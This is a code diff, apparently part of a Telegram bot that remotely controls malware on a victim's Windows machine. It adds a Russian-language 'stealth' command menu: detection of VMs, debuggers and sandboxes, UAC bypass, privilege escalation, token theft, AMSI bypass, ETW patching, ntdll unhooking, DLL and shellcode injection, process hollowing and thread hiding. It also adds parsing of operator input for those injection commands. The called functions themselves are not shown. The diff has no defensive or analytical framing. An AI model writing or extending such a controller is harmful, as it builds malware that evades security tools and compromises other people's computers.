@@ -1,0 +1,98 @@
+    # --- стелс ---
+    if т == "🔍 Проверка VM":
+        tg_отправить(anti_vm(), rkb_стелс())
+        return
+    if т == "🔍 Проверка отладки":
+        tg_отправить(anti_debug(), rkb_стелс())
+        return
+    if т == "🔍 Проверка песочницы":
+        tg_отправить(anti_sandbox(), rkb_стелс())
+        return
+    if т == "🎭 Маскировка":
+        tg_отправить(masquerade(), rkb_стелс())
+        return
+    if т == "⬆️ Обход UAC":
+        tg_отправить(uac_bypass(), rkb_стелс())
+        return
+    if т == "👑 Повышение прав":
+        tg_отправить(priv_esc(), rkb_стелс())
+        return
+    if т == "🔑 Кража токена":
+        СОСТОЯНИЕ["ожидание"] = "steal_token"
+        tg_отправить("🔑 Введи pid:", rkb_стелс())
+        return
+    if т == "🛡 Обход AMSI":
+        tg_отправить(amsi_bypass(), rkb_стелс())
+        return
+    if т == "🛡 Патч ETW":
+        tg_отправить(etw_patch(), rkb_стелс())
+        return
+    if т == "🧬 Восстановить ntdll":
+        tg_отправить(unhook_ntdll(), rkb_стелс())
+        return
+    if т == "💉 Внедрить DLL":
+        СОСТОЯНИЕ["ожидание"] = "inject_dll"
+        tg_отправить("💉 Введи pid|путь_к_dll:", rkb_стелс())
+        return
+    if т == "💉 Внедрить шеллкод":
+        СОСТОЯНИЕ["ожидание"] = "inject_shellcode"
+        tg_отправить("💉 Введи pid|shellcode_hex:", rkb_стелс())
+        return
+    if т == "🕳 Подмена процесса":
+        СОСТОЯНИЕ["ожидание"] = "hollow_process"
+        tg_отправить("🕳 Введи target_exe|payload_exe:", rkb_стелс())
+        return
+    if т == "🔑 Украсть токен":
+        СОСТОЯНИЕ["ожидание"] = "steal_token"
+        tg_отправить("🔑 Введи pid:", rkb_стелс())
+        return
+    if т == "🙈 Скрыть поток":
+        tg_отправить(hide_thread(), rkb_стелс())
+        return
+    if т == "🐕 Сторож":
+        tg_отправить(watchdog_start(), rkb_стелс())
+        return
+    if т == "⏹ Стоп сторож":
+        tg_отправить(watchdog_stop(), rkb_стелс())
+        return
+
+
+
+
+
+
+
+
+
+
+
+
+
+    if ожидание == "inject_dll":
+        части = текст.split("|")
+        if len(части) < 2:
+            tg_отправить("❌ Формат: pid|путь_к_dll", rkb_стелс())
+            return
+        tg_отправить(inject_dll(части[0].strip(), части[1].strip()), rkb_стелс())
+        return
+    if ожидание == "inject_shellcode":
+        части = текст.split("|")
+        if len(части) < 2:
+            tg_отправить("❌ Формат: pid|shellcode_hex", rkb_стелс())
+            return
+        tg_отправить(inject_shellcode(части[0].strip(), части[1].strip()), rkb_стелс())
+        return
+    if ожидание == "hollow_process":
+        части = текст.split("|")
+        if len(части) < 2:
+            tg_отправить("❌ Формат: target_exe|payload_exe", rkb_стелс())
+            return
+        tg_отправить(hollow_process(части[0].strip(), части[1].strip()), rkb_стелс())
+        return
+    if ожидание == "steal_token":
+        tg_отправить(steal_token(текст.strip()), rkb_стелс())
+        return
+
+
+
+        
